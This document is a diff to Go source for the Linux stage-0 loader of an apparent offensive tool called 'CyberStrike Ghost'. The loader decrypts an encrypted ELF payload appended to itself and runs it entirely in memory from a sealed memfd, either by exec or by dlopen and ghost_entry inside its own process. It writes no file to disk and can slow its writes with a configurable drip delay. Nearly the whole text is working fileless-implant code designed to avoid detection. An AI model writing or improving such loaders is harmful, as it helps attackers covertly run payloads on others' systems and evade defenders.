@@ -1,48 +1,45 @@
 //go:build linux && amd64
 
-// CyberStrike Ghost Linux memfd ELF loader (Stage-0 equivalent).
+// CyberStrike Ghost Linux in-process ELF loader (Stage-0 equivalent).
 //
 // The wrapper PE/ELF chain for Windows maps Stage-1 and reflectively loads the
-// core PE in-process. On Linux the equivalent no-disk staging uses a memfd:
-// the loader decrypts the appended sealed Rust core ELF and executes it from
-// an anonymous memory-backed file descriptor via /proc/self/fd/N. No temporary
-// file is ever written to the filesystem.
+// core PE in-process. On Linux the equivalent no-disk staging decrypts the
+// appended sealed Rust core ELF into a sealed memfd and either dlopens the
+// shared-object core into this process and calls ghost_entry (same-process ELF
+// reflection) or, for legacy ET_EXEC cores, executes it via /proc/self/fd/N.
+// No temporary file is ever written to the filesystem.
 package main
 
 import (
-	"crypto/aes"
-	"crypto/cipher"
 	"crypto/sha256"
 	"encoding/binary"
-	"encoding/hex"
 	"errors"
 	"os"
 	"strconv"
 	"time"
 
+	"golang.org/x/crypto/chacha20poly1305"
 	"golang.org/x/sys/unix"
 )
 
 const (
-	headerSize     = 56
-	footerSize     = 32
-	pkgMagic       = "CSGHOST1"
-	footerMagic    = "CSGHOSTF"
-	pkgVersion     = uint32(1)
-	aadCore        = "cyberstrike:stage2"
-	keyBindingPref = "cyberstrike-ghost-key-v1|"
-	coreKeyLabel   = "cyberstrike/ghost/core/v1"
-	dripChunkBytes = 64 * 1024
-	maxCoreBytes   = 192 << 20
-	flagLinuxMemfd = uint32(1)
+	headerSize      = 56
+	footerSize      = 32
+	pkgMagic        = "CSGHOST1"
+	footerMagic     = "CSGHOSTF"
+	pkgVersion      = uint32(1)
+	aadCore         = "cyberstrike:stage2"
+	keyBindingPref  = "cyberstrike-ghost-key-v1|"
+	coreKeyLabel    = "cyberstrike/ghost/core/v1"
+	dripChunkBytes  = 64 * 1024
+	maxCoreBytes    = 192 << 20
+	flagLinuxShared = uint32(1)
+	configEmbedded  = byte(0)
+	configEnvBound  = byte(1)
 )
 
 // Populated by internal/ghostbuild via -ldflags -X.
-var (
-	embeddedMasterKeyHex string
-	envBindName          string
-	dripDelayMsText      = "0"
-)
+var dripDelayMsText = "0"
 
 func deriveKey(master []byte, label string) []byte {
 	h := sha256.New()
@@ -76,6 +73,33 @@ func parseFooter(tail []byte) (uint64, uint64, error) {
 	return off, size, nil
 }
 
+func readConfigMaster(cfg []byte) ([]byte, error) {
+	if len(cfg) < 1 {
+		return nil, errors.New("missing Ghost loader config")
+	}
+	switch cfg[0] {
+	case configEmbedded:
+		if len(cfg) != 1+32 {
+			return nil, errors.New("invalid embedded master key config")
+		}
+		master := make([]byte, 32)
+		copy(master, cfg[1:])
+		return master, nil
+	case configEnvBound:
+		name := string(cfg[1:])
+		if name == "" || len(name) > 255 {
+			return nil, errors.New("invalid env binding name")
+		}
+		value := os.Getenv(name)
+		if value == "" {
+			return nil, errors.New("environment binding missing")
+		}
+		return deriveEnvMaster(name, value), nil
+	default:
+		return nil, errors.New("unknown Ghost loader config mode")
+	}
+}
+
 func decryptCore(pkg []byte) ([]byte, error) {
 	if len(pkg) < headerSize || string(pkg[0:8]) != pkgMagic || binary.LittleEndian.Uint32(pkg[8:12]) != pkgVersion {
 		return nil, errors.New("invalid Ghost package header")
@@ -85,46 +109,29 @@ func decryptCore(pkg []byte) ([]byte, error) {
 	stage1Len := binary.LittleEndian.Uint64(pkg[24:32])
 	coreOff := binary.LittleEndian.Uint64(pkg[32:40])
 	coreLen := binary.LittleEndian.Uint64(pkg[40:48])
-	if flags != flagLinuxMemfd || stage1Off != 0 || stage1Len != 0 || coreOff != headerSize ||
-		coreLen <= 28 || coreLen > maxCoreBytes || coreOff+coreLen > uint64(len(pkg)) {
+	cfgLen := uint64(binary.LittleEndian.Uint32(pkg[48:52]))
+	if flags != flagLinuxShared || stage1Off != 0 || stage1Len != 0 ||
+		coreLen <= 24+16 || coreLen > maxCoreBytes ||
+		coreOff != headerSize+cfgLen || coreOff+cfgLen < coreOff ||
+		headerSize+cfgLen > uint64(len(pkg)) ||
+		coreOff+coreLen > uint64(len(pkg)) {
 		return nil, errors.New("invalid Linux Ghost package layout")
 	}
-	var master []byte
-	if envBindName != "" {
-		value := os.Getenv(envBindName)
-		if value == "" {
-			return nil, errors.New("environment binding missing")
-		}
-		master = deriveEnvMaster(envBindName, value)
-	} else {
-		if len(embeddedMasterKeyHex) != 64 {
-			return nil, errors.New("embedded master key missing")
-		}
-		decoded, err := hex.DecodeString(embeddedMasterKeyHex)
-		if err != nil || len(decoded) != 32 {
-			return nil, errors.New("invalid embedded master key")
-		}
-		master = decoded
+	master, err := readConfigMaster(pkg[headerSize : headerSize+cfgLen])
+	if err != nil {
+		return nil, err
 	}
 	defer zeroBytes(master)
 	key := deriveKey(master, coreKeyLabel)
 	defer zeroBytes(key)
 	blob := pkg[coreOff : coreOff+coreLen]
-	nonce := blob[:12]
-	tag := blob[12:28]
-	ct := blob[28:]
-	block, err := aes.NewCipher(key)
+	nonce := blob[:24]
+	ct := blob[24:]
+	aead, err := chacha20poly1305.NewX(key)
 	if err != nil {
 		return nil, err
 	}
-	gcm, err := cipher.NewGCM(block)
-	if err != nil {
-		return nil, err
-	}
-	sealed := make([]byte, 0, len(ct)+len(tag))
-	sealed = append(sealed, ct...)
-	sealed = append(sealed, tag...)
-	plain, err := gcm.Open(nil, nonce, sealed, []byte(aadCore))
+	plain, err := aead.Open(nil, nonce, ct, []byte(aadCore))
 	if err != nil {
 		return nil, errors.New("core authentication failed")
 	}
@@ -135,11 +142,15 @@ func decryptCore(pkg []byte) ([]byte, error) {
 	return plain, nil
 }
 
-func execMemfd(core []byte) error {
-	fd, err := unix.MemfdCreate("ghost-core", 0)
-	if err != nil {
-		return err
+func isSharedELF(core []byte) bool {
+	if len(core) < 64 {
+		return false
 	}
+	// ELF e_type at offset 16 (little-endian): ET_DYN = 3.
+	return binary.LittleEndian.Uint16(core[16:18]) == 3
+}
+
+func writeDrip(fd int, core []byte) error {
 	dripMs, _ := strconv.Atoi(dripDelayMsText)
 	if dripMs < 0 {
 		dripMs = 0
@@ -154,7 +165,6 @@ func execMemfd(core []byte) error {
 			end = len(core)
 		}
 		if _, err := unix.Write(fd, core[off:end]); err != nil {
-			_ = unix.Close(fd)
 			return err
 		}
 		off = end
@@ -162,12 +172,33 @@ func execMemfd(core []byte) error {
 			time.Sleep(time.Duration(dripMs) * time.Millisecond)
 		}
 	}
+	return nil
+}
+
+func runCore(core []byte) error {
+	shared := isSharedELF(core)
+	fd, err := unix.MemfdCreate("ghost-core", 0)
+	if err != nil {
+		return err
+	}
+	if err := writeDrip(fd, core); err != nil {
+		zeroBytes(core)
+		_ = unix.Close(fd)
+		return err
+	}
 	zeroBytes(core)
 	if err := unix.Fchmod(fd, 0o700); err != nil {
 		_ = unix.Close(fd)
 		return err
 	}
+	// Prevent modification after write; dlopen/exec only need read/execute.
+	seals := unix.F_SEAL_SEAL | unix.F_SEAL_SHRINK | unix.F_SEAL_GROW | unix.F_SEAL_WRITE
+	_, _ = unix.FcntlInt(uintptr(fd), unix.F_ADD_SEALS, seals)
 	path := "/proc/self/fd/" + strconv.Itoa(fd)
+	if shared && sharedLoaderSupported() {
+		_, err := callSharedCore(path)
+		return err
+	}
 	return unix.Exec(path, os.Args, os.Environ())
 }
 
@@ -208,7 +239,7 @@ func run() error {
 	if err != nil {
 		return err
 	}
-	return execMemfd(core)
+	return runCore(core)
 }
 
 func main() {
